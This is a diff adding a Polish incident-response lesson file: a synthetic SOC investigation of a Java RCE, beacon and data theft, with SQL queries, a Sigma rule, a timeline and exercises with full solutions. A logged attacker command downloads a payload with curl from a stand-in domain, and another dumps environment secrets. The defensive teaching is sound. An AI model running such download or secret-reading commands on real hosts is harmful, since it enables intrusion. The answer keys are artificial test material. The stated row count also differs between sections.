@@ -1,5 +1,1430 @@
 {
-  "theory": [],
-  "exercises": [],
-  "quiz": []
+  "theory": [
+    {
+      "type": "INTRO",
+      "heading": "Boss: sześć godzin, pięć źródeł, jeden incydent",
+      "body": "Przejmujesz zmianę. W SIEM jest 29 105 syntetycznych zdarzeń z 16 grudnia 2026, od 08:00 do 14:00 UTC: web (14 491), procesy (707), DNS (5 182), przepływy (6 313) i baza danych (2 412). Tylko 439 z nich należy do incydentu. Obok są legalne zdarzenia, które wyglądają groźniej: skaner, wdrożenie, monitoring i kopia bazy. Jeden serwer ma źle ustawiony zegar. Zadanie: znajdź incydent, zbuduj poprawną oś czasu, ustal, co wiadomo na pewno, i napisz raport. Najpierw spróbuj samodzielnie: opcja --csv katalog zapisuje surowe dane do pięciu plików. Rozwiązanie zaczyna się w kolejnych blokach.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Alert, hipoteza, dowód i zakres",
+      "body": "Alert to wskazówka, a nie wniosek. Hipoteza to zdanie, które da się obalić, np. „aplikacja na sklep-api-1 wykonała polecenie z zewnątrz”. Dowód to zdarzenie wraz ze źródłem, czasem i zapytaniem, którym je znaleziono. Pivot: przejście od jednej encji do kolejnej (adres → host → proces → domena → konto). Zakres (scope) odpowiada, które hosty, konta i dane objął atak. Oś czasu łączy źródła w jednej strefie i po korekcie zegarów. W raporcie rozdziel trzy kategorie: fakty, wnioski z podanym stopniem pewności i niewiadome. W tym incydencie odczyt bazy jest faktem, wyprowadzenie tych danych — mocnym wnioskiem, a liczba dotkniętych osób — niewiadomą.",
+      "code": null
+    },
+    {
+      "type": "ANALOGY",
+      "heading": "Nagrania z kilku kamer",
+      "body": "Detektyw ogląda nagrania z pięciu kamer. Na jednej podejrzany wychodzi z magazynu, zanim na innej w ogóle wszedł do budynku. To nie podróż w czasie, tylko kamera z zegarem spóźnionym o siedem minut. Detektyw szuka zdarzenia widocznego na obu nagraniach, np. błysku lampy, i wyrównuje czas. Dopiero potem układa kolejność. W SOC takim błyskiem jest jedno połączenie zapisane przez klienta i przez serwer.",
+      "code": null
+    },
+    {
+      "type": "VISUAL_EXAMPLE",
+      "heading": "Siedem zapytań zmiany i co znalazły",
+      "body": "id  hipoteza                       wyników   co to było\nH1  ≥ 50 odpowiedzi 404 na adres          2   1 zgłoszony skaner, 1 atakujący\nH2  powłoka uruchomiona przez java        3   wszystkie z incydentu\nH3  każda powłoka sh                      4   2 wdrożenie, 2 incydent\nH4  domena tylko jednego serwera          1   domena atakującego\nH5  regularne małe połączenia             3   2 monitoring, 1 beacon\nH6  konto raport według hosta             2   1 zwykły, 1 nowy host\nH7  ponad 10 MB z serwera                 2   1 kopia, 1 wyprowadzenie danych\n\nKażde zapytanie samo w sobie daje za mało albo zbyt wiele. H1 na pierwszym miejscu pokazuje legalny skaner, a H7 — legalną kopię, około sto razy większą od kradzieży. Incydent wskazują encje powtarzające się w kilku wynikach: host sklep-api-1 i adres 203.0.113.80.",
+      "code": null,
+      "image": "netsec/ns26-12-1.svg",
+      "imageAlt": "Trop mylący czy incydent?. Wygląda groźnie: skaner: 400 × 404: kopia bazy: 4,8 GB: monitoring co 60 s. Co rozstrzyga?: zgłoszenia zmian: proces nadrzędny: nowy cel, jeden host. Prawdziwy incydent: 90 × 404 i jeden POST: 47,5 MB do nowego adresu: beacon od 09:43. Największa liczba w wyniku zapytania należała zwykle do legalnego procesu."
+    },
+    {
+      "type": "CODE_BASIC",
+      "heading": "Pierwszy pewny ślad: powłoka z procesu java",
+      "body": "Aplikacja webowa rzadko ma powód uruchamiać powłokę. Porównaj H2 (rodzic = java) z H3 (każda powłoka), które łapie też wdrożenie.",
+      "code": "SELECT ts, host, polecenie FROM proc WHERE rodzic = 'java' AND proces IN ('sh','bash') ORDER BY ts;\n\n-- wynik:\n-- sklep-api-1  sh -c id\n-- sklep-api-1  sh -c env\n-- sklep-api-1  sh -c curl -o /tmp/.s https://cdn-static-sync.example/s\n\nSELECT host, rodzic, COUNT(*) AS n FROM proc WHERE proces = 'sh' GROUP BY host, rodzic ORDER BY n DESC;\n\n-- wynik (host, rodzic, liczba):\n-- sklep-api-1  java  3\n-- sklep-api-1  /tmp/.s  1\n-- sklep-api-1  ci-agent  1\n-- sklep-api-2  ci-agent  1"
+    },
+    {
+      "type": "CODE_PRACTICAL",
+      "heading": "Beacon: regularność to za mało",
+      "body": "Odstępy między małymi połączeniami liczy funkcja okna LAG. Najbardziej regularny okazał się legalny monitoring.",
+      "code": "WITH d AS (SELECT src, dst, ts - LAG(ts) OVER (PARTITION BY src, dst ORDER BY ts) AS odstep FROM flow WHERE dport = 443 AND bajty_out < 1000)\nSELECT src, dst, COUNT(odstep) AS n, AVG(odstep) AS sr, SQRT(AVG(odstep*odstep) - AVG(odstep)*AVG(odstep)) AS odch\nFROM d GROUP BY src, dst HAVING n >= 50 AND odch < 15 ORDER BY odch DESC;\n\n-- źródło        cel            odstępów  średnia s  odchylenie s\n-- sklep-api-1  203.0.113.80        155       60,4           4,4\n-- sklep-api-2  192.0.2.10          359       60,0           0,4\n-- sklep-api-1  192.0.2.10          359       60,0           0,4\n\n-- rozstrzyga kontekst: monitoring działa z obu hostów do znanego adresu,\n-- a 203.0.113.80 pojawia się od 09:43 i tylko na sklep-api-1"
+    },
+    {
+      "type": "STEP_BY_STEP",
+      "heading": "Przebieg śledztwa",
+      "body": "1) Zapoznaj się ze zmianą: zgłoszenia na dziś to skaner 10.20.9.9, wdrożenie o 09:05 i przesunięta kopia bazy o 08:10.\n2) Zacznij od sygnału najtrudniejszego do wyjaśnienia legalnie: H2, trzy powłoki z java na sklep-api-1.\n3) Cofnij się: sekundę wcześniej POST /api/import z 198.51.100.23 zakończył się kodem 500; ten sam adres od 09:12 szukał ścieżek.\n4) Idź naprzód: pobrany plik /tmp/.s, domena cdn-static-sync.example, beacon do 203.0.113.80.\n5) Zapytaj, co host robił dalej: konto raport zalogowało się do bazy z sklep-api-1, choć zwykle łączy się z raporty-01.\n6) Wyrównaj zegar db-01, inaczej odczyty wypadną przed logowaniem widocznym w przepływach.\n7) Oceń skutek: trzy duże odczyty i 47,5 MB wysłane do tego samego adresu.\n8) Sprawdź zakres: sklep-api-2 nie ma powłoki z java, domeny ani połączeń z 203.0.113.80.\n9) Eskaluj po kroku 2–3, a nie po ukończeniu osi czasu. Izolacja hosta nie czeka na raport.",
+      "code": null
+    },
+    {
+      "type": "DEFINITION",
+      "heading": "Oś czasu po korekcie zegara",
+      "body": "Serwer db-01 zapisał logowanie konta raport o 10:13:05, a przepływ tego samego połączenia (ten sam host i port źródłowy) ma czas 10:20:05. Na 2 405 parach połączeń mediana różnicy wynosi -419,97 s, więc do czasów bazy dodajemy 7 minut. Gwiazdka oznacza czas po korekcie, z dokładnością do ok. 1 s.\n\n09:12:00  web  początek rozpoznania z 198.51.100.23\n09:41:07  web  POST /api/import, kod 500\n09:41:08  proc java uruchamia sh\n09:41:40  proc odczyt zmiennych środowiska\n09:43:30  proc uruchomienie pobranego pliku /tmp/.s\n09:43:31  flow pierwszy beacon do 203.0.113.80\n10:20:04  db*  logowanie konta raport z sklep-api-1\n10:23:59  db*  pierwszy duży odczyt klientów\n10:37:59  db*  ostatni duży odczyt\n10:45:03  flow początek wyprowadzania danych\n11:08:46  flow ostatnia duża porcja\n11:15:00  proc usunięcie /tmp/eksport.gz\n12:19:33  dns  ostatni beacon w danych\n\nBez korekty początek wyprowadzania danych byłby oddalony od ostatniego odczytu o 14 minut zamiast 7. Ostatni beacon to ostatni widoczny w danych, a nie dowód, że atakujący odszedł.",
+      "code": null,
+      "image": "netsec/ns26-12-2.svg",
+      "imageAlt": "Zegar, który odwraca kolejność. Log bazy: logowanie 10:13:05: serwer db-01: zegar spóźniony. Wspólne połączenia: 2 405 par: mediana -419,97 s: ten sam port źródłowy. Po korekcie: logowanie ok. 10:20:05: zgodne z przepływem: surowy log bez zmian. Najpierw wyrównaj zegary, potem wnioskuj o przyczynie i skutku."
+    },
+    {
+      "type": "USAGE",
+      "heading": "Co wiemy, co wnioskujemy, czego nie wiemy",
+      "body": "Fakty: java uruchomiła powłokę na sklep-api-1; konto raport odczytało z tego hosta 142 330 wierszy; host wysłał 47,5 MB do 203.0.113.80.\nWniosek o wysokiej pewności: POST /api/import był punktem wejścia (jedna sekunda różnicy, ten sam adres co rozpoznanie). Potwierdzi go treść żądania i analiza kodu.\nWniosek o wysokiej pewności: hasło konta raport pochodziło ze zmiennych środowiska (polecenie env przed użyciem konta). Trzeba sprawdzić, czy hasło tam było.\nWniosek o wysokiej pewności: wysłano odczytane dane (kolejność, plik eksport.gz, ten sam host). Ruch był szyfrowany, więc treści nie widać.\nNiewiadome: liczba osób (wiersze z trzech odczytów mogą się powtarzać), rodzaj kolumn, inne działania pliku /tmp/.s.",
+      "code": null,
+      "image": "netsec/ns26-12-3.svg",
+      "imageAlt": "Łańcuch ataku na osi czasu. Wejście: 09:12 rozpoznanie: 09:41 powłoka z java: 09:43 beacon. Dane: 10:20 konto raport: 10:24–10:38 odczyty: 142 330 wierszy. Wyjście: 10:45–11:08 wysyłka: 47,5 MB: 11:15 usunięcie pliku. Od powłoki do pierwszego dużego odczytu: 42,9 min. Tyle było na reakcję."
+    },
+    {
+      "type": "PITFALL",
+      "heading": "Na czym przegrywa się tę zmianę",
+      "body": "Wybór największego wyniku: kopia bazy wysłała 4,8 GB, a kradzież 47,5 MB.\nUznanie beacona za monitoring, bo „też co minutę”, albo odwrotnie: alarm na monitoring, bo jest bardziej regularny.\nUkładanie osi po surowym czasie: w logu bazy logowanie ma 10:13:05, a w przepływach 10:20:05.\nZatrzymanie na pierwszym znalezisku: samo RCE bez sprawdzenia konta i bazy pomija wyciek danych.\nPodanie „wyciekły dane 142 330 klientów” — to liczba wierszy, a nie osób.\nRestart hosta przed zabezpieczeniem pamięci: plik /tmp/.s i klucze w pamięci mogą zniknąć.\nZmiana hasła konta raport bez izolacji hosta: atakujący nadal ma powłokę i przeczyta nowe hasło.\nCzekanie z eskalacją na komplet odpowiedzi.",
+      "code": null,
+      "image": "netsec/ns26-12-4.svg",
+      "imageAlt": "Kolejność reakcji. 1. Odetnij: izolacja hosta: blokada adresu C2: bez restartu. 2. Zabezpiecz i ustal: pamięć i dysk: te same zapytania wszędzie: zakres danych. 3. Napraw: wymiana sekretów: poprawka importu: czysty obraz. Wymiana hasła przed izolacją daje atakującemu także nowe hasło."
+    },
+    {
+      "type": "NOTE",
+      "heading": "Z perspektywy Java developera",
+      "body": "Prawie każdy etap dało się utrudnić w aplikacji i jej wdrożeniu. Punkt importu: walidacja formatu, brak deserializacji nieufnych danych i brak wywołań powłoki. Kontener: użytkownik bez uprawnień, system plików tylko do odczytu, obraz bez sh i curl (24/08). Sekrety: usługa sklepu nie powinna znać hasła konta raportowego; osobne konto na usługę i minimalne prawa do tabel. Sieć: serwer API łączy się tylko z listą znanych adresów, więc beacon i wyprowadzenie danych zostałyby zablokowane. Logi: identyfikator żądania w logu web i błędzie aplikacji pozwoliłby powiązać POST z wyjątkiem bez zgadywania po czasie. Zegar: synchronizacja NTP na każdym hoście i alert na odchylenie większe niż sekunda.",
+      "code": null
+    },
+    {
+      "type": "CODE_WRONG",
+      "heading": "Raport, który utrudnia decyzję",
+      "body": "Brzmi pewnie, ale miesza fakty z domysłami i nie mówi, co robić.",
+      "code": "Temat: Atak hakerski!!!\n\nHakerzy z zagranicy ukradli dane 142330 klientów.\nO 10:13 zalogowali się do bazy. Użyli prawdopodobnie Log4Shell.\nSystem już jest bezpieczny, zrestartowaliśmy serwer.\n\n# Co jest źle:\n# - pochodzenie atakującego: brak dowodu, adres IP to nie narodowość\n# - 142330 to wiersze z trzech odczytów, nie liczba osób\n# - 10:13 to czas z zegara spóźnionego o 7 minut (było 10:20)\n# - Log4Shell: nic w danych na to nie wskazuje\n# - restart zniszczył dowody w pamięci i niczego nie naprawił\n# - brak listy decyzji, właścicieli i niewiadomych"
+    },
+    {
+      "type": "CODE_RIGHT",
+      "heading": "Raport wstępny na jedną stronę",
+      "body": "Wniosek na początku, potem fakty z czasem, pewność ocen, niewiadome i decyzje.",
+      "code": "Incydent: wykonanie kodu i prawdopodobny wyciek danych klientów   P1\nStan na 14:00 UTC, 16.12.2026. Wszystkie czasy UTC, db-01 po korekcie +7 min.\n\nWniosek: atakujący przejął sklep-api-1 i odczytał dane z bazy klientów.\nDane najprawdopodobniej opuściły firmę.\n\nFakty\n- 09:41:07  żądanie do /api/import z 198.51.100.23\n- 09:41:08  aplikacja uruchomiła powłokę\n- 10:20:04  konto raport użyte z sklep-api-1\n- 10:23:59–10:37:59  odczyt 142 210 wierszy w trzech zapytaniach\n- 10:45:03–11:08:46  wysłano 47,5 MB do 203.0.113.80 (z beaconem)\n\nZakres: sklep-api-1, konto raport, baza klientów. Na sklep-api-2 brak śladów\n  w dostępnych logach.\nNie wiadomo: liczba osób, kolumny, treść wysłanych danych, podatność.\n\nDecyzje i właściciele\n1. Izolacja sklep-api-1 z zachowaniem pamięci i dysku — SOC, natychmiast\n2. Blokada 203.0.113.80 i domeny, wymiana sekretów PO izolacji — sieć, platforma\n3. Wyłączenie /api/import do czasu poprawki — zespół sklepu\n4. Ocena naruszenia danych osobowych — inspektor ochrony danych, dziś"
+    },
+    {
+      "type": "SUMMARY",
+      "heading": "Najważniejsze fakty",
+      "body": "Z 29 105 zdarzeń 439 opisywało incydent, a największe liczby w zapytaniach należały do legalnych procesów. Śledztwo prowadziło od powłoki z java do adresu, domeny, konta i danych; powtarzające się encje były ważniejsze niż pojedynczy próg. Od wykonania kodu do pierwszego dużego odczytu minęło 42,9 min, a do początku wyprowadzania danych 63,9 min: alert na powłokę z java i szybka izolacja mogły temu zapobiec. Zegar db-01 spóźniał się o 7 minut, co wykazały 2 405 połączenia zapisane po obu stronach. Dobry raport oddziela fakty od wniosków i niewiadomych oraz kończy się decyzjami z właścicielem.",
+      "code": null
+    }
+  ],
+  "exercises": [
+    {
+      "prompt": "Trzy powłoki uruchomione przez java na jednym serwerze — przygotuj analizę i test poprawki.\nPolecenia id, env i curl w ciągu dwóch minut, konto app.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H2.",
+      "solution": "Wniosek: Zdalne wykonanie kodu w aplikacji.\nSprawdzenie: Żądania HTTP do tego hosta z tej samej sekundy.\nOdbiór: Host odizolowany, punkt wejścia wskazany i wyłączony.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Powłoka sh uruchomiona przez ci-agent o 09:05 — przygotuj analizę i test poprawki.\nNa obu serwerach API jednocześnie, polecenie restart.sh.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H3.",
+      "solution": "Wniosek: Zwykłe wdrożenie.\nSprawdzenie: Zgłoszenie wdrożenia i proces nadrzędny.\nOdbiór: Reguła patrzy na rodzica java, a nie na każdą powłokę.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Czterysta odpowiedzi 404 dla adresu 10.20.9.9 — przygotuj analizę i test poprawki.\nAdres wewnętrzny, zgłoszone okno skanowania od 08:30.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H1.",
+      "solution": "Wniosek: Uprawniony skan podatności.\nSprawdzenie: Zgłoszenie skanu z adresem i godziną.\nOdbiór: Skaner wyłączony z reguły tylko w swoim oknie.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Dziewięćdziesiąt odpowiedzi 404 dla 198.51.100.23 — przygotuj analizę i test poprawki.\nŚcieżki /actuator, /.git, /backup, potem jeden POST z kodem 500.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H1.",
+      "solution": "Wniosek: Rozpoznanie poprzedzające atak.\nSprawdzenie: Wszystkie późniejsze żądania tego adresu.\nOdbiór: Adres powiązany z wejściem i dodany do osi czasu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Logowanie do bazy wcześniejsze niż połączenie sieciowe — przygotuj analizę i test poprawki.\nLog bazy pokazuje 10:13:05, przepływ 10:20:05 dla tego samego portu.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: zegar.",
+      "solution": "Wniosek: Spóźniony zegar serwera bazy.\nSprawdzenie: Różnica czasu na wielu wspólnych połączeniach.\nOdbiór: Oś czasu z opisaną korektą +7 min i naprawiony NTP.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Konto raport loguje się z serwera API — przygotuj analizę i test poprawki.\nZwykle łączy się tylko z raporty-01 i czyta ok. 1000 wierszy na godzinę.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H6.",
+      "solution": "Wniosek: Użycie skradzionych poświadczeń.\nSprawdzenie: Miejsca, w których zapisano hasło tego konta.\nOdbiór: Konto ograniczone do swojego hosta, hasło wymienione.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Połączenie co 60 s do 203.0.113.80 — przygotuj analizę i test poprawki.\nTylko z sklep-api-1, zaczyna się kilka sekund po pobraniu pliku.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H5.",
+      "solution": "Wniosek: Beacon złośliwego oprogramowania.\nSprawdzenie: Proces otwierający połączenie i początek zjawiska.\nOdbiór: Połączenie zablokowane, żaden inny host nie łączy się z adresem.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Połączenie co 60 s do 192.0.2.10 z obu serwerów — przygotuj analizę i test poprawki.\nTrwa od początku danych, odchylenie 0,4 s, adres systemu monitoringu.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H5.",
+      "solution": "Wniosek: Legalny monitoring.\nSprawdzenie: Konfiguracja agenta i lista adresów monitoringu.\nOdbiór: Wyjątek obejmuje tylko agenta i jego adres.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Serwer bazy wysłał 4,8 GB o 08:10 — przygotuj analizę i test poprawki.\nCel 10.20.7.7 to magazyn kopii, istnieje zgłoszenie przesunięcia.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H7.",
+      "solution": "Wniosek: Przesunięta kopia zapasowa.\nSprawdzenie: Zgłoszenie, adres docelowy i konto kopia.\nOdbiór: Transfer potwierdzony przez właściciela kopii.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Serwer API wysłał 47,5 MB w 25 minut — przygotuj analizę i test poprawki.\nDwadzieścia porcji po ok. 2 MB do adresu beacona, po dużych odczytach bazy.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H7.",
+      "solution": "Wniosek: Prawdopodobne wyprowadzenie danych.\nSprawdzenie: Kolejność odczytów, pliku eksport.gz i transferu.\nOdbiór: Zakres danych ustalony z logu bazy, ocena naruszenia rozpoczęta.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Domena cdn-static-sync.example odpytywana przez jeden host — przygotuj analizę i test poprawki.\nNazwa przypomina CDN, nikt inny jej nie używa.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. Lab: H4.",
+      "solution": "Wniosek: Domena sterująca atakującego.\nSprawdzenie: Pierwsze wystąpienie i proces na hoście.\nOdbiór: Domena zablokowana, a próby użycia alarmują.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Raport podaje wyciek danych 142 330 osób — przygotuj analizę i test poprawki.\nLiczba pochodzi z sumy wierszy kilku zapytań.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. USAGE.",
+      "solution": "Wniosek: Pomylenie wierszy z osobami.\nSprawdzenie: Unikalne identyfikatory klientów w odtworzonych zapytaniach.\nOdbiór: Raport podaje wiersze i zaznacza, że liczba osób jest nieznana.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Zespół chce natychmiast zrestartować sklep-api-1 — przygotuj analizę i test poprawki.\nPlik /tmp/.s działa, pamięć nie została zapisana.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. PITFALL.",
+      "solution": "Wniosek: Ryzyko utraty dowodów ulotnych.\nSprawdzenie: Możliwość odcięcia sieci bez wyłączania hosta.\nOdbiór: Izolacja sieciowa, zrzut pamięci, potem odtworzenie z czystego obrazu.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Hasło konta raport wymieniono, a host nadal działa w sieci — przygotuj analizę i test poprawki.\nAtakujący ma powłokę w procesie aplikacji.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. PITFALL.",
+      "solution": "Wniosek: Zła kolejność działań naprawczych.\nSprawdzenie: Aktywność beacona po wymianie hasła.\nOdbiór: Najpierw izolacja hosta, potem wymiana sekretów.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Polecenie env tuż przed użyciem konta raport — przygotuj analizę i test poprawki.\nZmienne środowiska zawierają hasła do baz.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. USAGE.",
+      "solution": "Wniosek: Prawdopodobne źródło skradzionego hasła.\nSprawdzenie: Lista zmiennych dostępnych dla procesu aplikacji.\nOdbiór: Usługa zna tylko własne sekrety, wszystkie pozostałe wymienione.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Na sklep-api-2 nie znaleziono śladów ataku — przygotuj analizę i test poprawki.\nSprawdzono powłoki, domenę, adres C2 i konto raport.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. STEP_BY_STEP.",
+      "solution": "Wniosek: Brak śladów w dostępnych logach.\nSprawdzenie: Te same zapytania dla każdego hosta i kompletność logów.\nOdbiór: Raport podaje, co sprawdzono i czego logi nie obejmują.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Beacon ucichł o 12:19 — przygotuj analizę i test poprawki.\nNikt nie wykonał blokady, plik nadal jest na dysku.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. DEFINITION.",
+      "solution": "Wniosek: Cisza bez znanej przyczyny, nie dowód końca.\nSprawdzenie: Stan procesu, inne adresy i mechanizmy autostartu.\nOdbiór: Incydent zamknięty dopiero po usunięciu dostępu i obserwacji.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Analityk eskalował dopiero po ukończeniu pełnej osi czasu — przygotuj analizę i test poprawki.\nPowłokę z java było widać ponad godzinę przed wyciekiem.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. STEP_BY_STEP.",
+      "solution": "Wniosek: Zbyt późna eskalacja.\nSprawdzenie: Czas od pierwszego mocnego dowodu do zgłoszenia.\nOdbiór: Powłoka z java eskalowana od razu, oś uzupełniana równolegle.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "W raporcie napisano „atak z kraju X” — przygotuj analizę i test poprawki.\nJedyny dowód to geolokalizacja adresu IP.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. CODE_WRONG.",
+      "solution": "Wniosek: Nieuprawnione przypisanie sprawcy.\nSprawdzenie: Niezależne dowody wykraczające poza adres.\nOdbiór: Raport podaje adres bez przypisywania narodowości.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Nie można powiązać żądania POST z wyjątkiem w aplikacji — przygotuj analizę i test poprawki.\nLog web i log aplikacji nie mają wspólnego pola.",
+      "hint": "Zapisz hipotezę, pomiar rozróżniający oraz dodatni i ujemny przypadek. NOTE.",
+      "solution": "Wniosek: Brak identyfikatora korelacji.\nSprawdzenie: Propagacja trace.id przez proxy i aplikację.\nOdbiór: Jedno zapytanie po trace.id łączy oba logi.\nNie zastępuj dowodu samym brakiem błędu w logu."
+    },
+    {
+      "prompt": "Zadanie główne: znajdź incydent w danych labu i zbuduj oś czasu.",
+      "hint": "python -I ns26_12_boss_lab.py --csv dane, potem siedem hipotez.",
+      "solution": "Wyniki zapytań:\nH1  ≥ 50 odpowiedzi 404 na adres          2   1 zgłoszony skaner, 1 atakujący\nH2  powłoka uruchomiona przez java        3   wszystkie z incydentu\nH3  każda powłoka sh                      4   2 wdrożenie, 2 incydent\nH4  domena tylko jednego serwera          1   domena atakującego\nH5  regularne małe połączenia             3   2 monitoring, 1 beacon\nH6  konto raport według hosta             2   1 zwykły, 1 nowy host\nH7  ponad 10 MB z serwera                 2   1 kopia, 1 wyprowadzenie danych\n\nOś czasu (UTC, * po korekcie zegara):\n09:12:00  web  początek rozpoznania z 198.51.100.23\n09:41:07  web  POST /api/import, kod 500\n09:41:08  proc java uruchamia sh\n09:41:40  proc odczyt zmiennych środowiska\n09:43:30  proc uruchomienie pobranego pliku /tmp/.s\n09:43:31  flow pierwszy beacon do 203.0.113.80\n10:20:04  db*  logowanie konta raport z sklep-api-1\n10:23:59  db*  pierwszy duży odczyt klientów\n10:37:59  db*  ostatni duży odczyt\n10:45:03  flow początek wyprowadzania danych\n11:08:46  flow ostatnia duża porcja\n11:15:00  proc usunięcie /tmp/eksport.gz\n12:19:33  dns  ostatni beacon w danych\n\nKryterium zaliczenia: wskazany host, punkt wejścia, konto, adres i domena C2, korekta zegara oraz cztery legalne tropy z uzasadnieniem."
+    },
+    {
+      "prompt": "Wyznacz przesunięcie zegara db-01 i popraw czas logowania.",
+      "hint": "Połącz tabele po hoście i porcie źródłowym.",
+      "solution": "SELECT d.ts - f.ts FROM db d JOIN flow f\n  ON f.src = d.klient AND f.sport = d.sport\n AND f.dst = 'db-01' AND f.dport = 5432;\n\nPar: 2 405, mediana -419,97 s. Baza zapisuje zdarzenie ułamek sekundy po otwarciu połączenia, więc 420 s zaokrąglamy do 7 minut. Logowanie: 10:13:05 + 7 min = 10:20:05. Mediana jest odporna na pojedyncze błędne pary. Surowych logów nie zmieniaj: zapisz czas poprawiony w osobnym polu. W prawdziwych danych sprawdź też, czy przesunięcie było stałe przez cały okres i czy porty się nie powtarzały."
+    },
+    {
+      "prompt": "Odróżnij beacon od monitoringu bez znajomości odpowiedzi.",
+      "hint": "Odchylenie, zasięg, początek, proces, cel.",
+      "solution": "Monitoring: 2 hosty, odchylenie 0,4 s, od początku danych, adres z konfiguracji. Beacon: 1 host, odchylenie 4,4 s (celowo losowe), od 09:43:31, zaraz po uruchomieniu /tmp/.s, adres nieznany. Sama regularność wskazałaby monitoring jako bardziej podejrzany. Dobra reguła: regularne połączenia ORAZ cel nowy w ostatnich 30 dniach ORAZ mało hostów. Test ujemny: nowy agent monitoringu na wszystkich serwerach nie powinien dać alertu krytycznego."
+    },
+    {
+      "prompt": "Oceń, w którym momencie dało się zatrzymać atak i co by to dało.",
+      "hint": "Czasy na osi od 09:41:08.",
+      "solution": "Powłoka z java: 09:41:08. Pierwszy duży odczyt: 10:23:59 (42,9 min później). Początek wyprowadzania: 10:45:03 (63,9 min później).\nPrzy MTTA 15 min i izolacji w kolejne 10 min host zostałby odcięty ok. 10:06, przed użyciem konta raport. Blokada dopiero po alercie o dużym transferze (ok. 10:50) ograniczyłaby wysyłkę, ale nie odczyt. Najbardziej opłaca się więc reguła H2 z gotową procedurą izolacji, a najtaniej — blokada nieznanych połączeń wychodzących."
+    },
+    {
+      "prompt": "Ułóż kolejność działań: wymiana haseł, izolacja, zrzut pamięci, blokada domeny, odtworzenie hosta, poprawka importu.",
+      "hint": "Najpierw odbierz dostęp, nie niszcząc dowodów.",
+      "solution": "1) Izolacja sieciowa sklep-api-1 (bez wyłączania) i równolegle blokada domeny oraz adresu dla całej firmy.\n2) Zrzut pamięci i kopia dysku.\n3) Wymiana wszystkich sekretów dostępnych na hoście, nie tylko konta raport, oraz unieważnienie sesji.\n4) Sprawdzenie pozostałych hostów tymi samymi zapytaniami.\n5) Poprawka lub wyłączenie /api/import na wszystkich instancjach; sklep-api-2 ma ten sam kod i tę samą podatność.\n6) Odtworzenie hosta z czystego obrazu, obserwacja i powrót do ruchu.\nOdtworzenie przed poprawką zaprosiłoby atakującego z powrotem."
+    },
+    {
+      "prompt": "Napisz regułę alertu dla powłoki z java i dwa testy: dodatni oraz ujemny.",
+      "hint": "Rodzic, proces potomny, wyjątek.",
+      "solution": "Sigma:\ntitle: Powłoka uruchomiona przez proces java\nstatus: experimental\nlogsource:\n  category: process_creation\n  product: linux\ndetection:\n  rodzic:\n    ParentImage|endswith: '/java'\n  powloka:\n    Image|endswith:\n      - '/sh'\n      - '/bash'\n      - '/dash'\n  condition: rodzic and powloka\nlevel: high\ntags:\n  - attack.execution\n  - attack.t1059.004\n\nTest dodatni: aplikacja testowa wykonuje ProcessBuilder(\"sh\", \"-c\", \"id\") → 1 alert. Test ujemny: wdrożenie przez ci-agent → 0 alertów. Luka: atakujący może działać wewnątrz JVM bez powłoki, dlatego reguła nie wystarcza sama."
+    },
+    {
+      "prompt": "Ustal możliwy zakres danych osobowych i przygotuj fakty dla inspektora ochrony danych.",
+      "hint": "Wiersze, unikalne osoby, kolumny, czas stwierdzenia.",
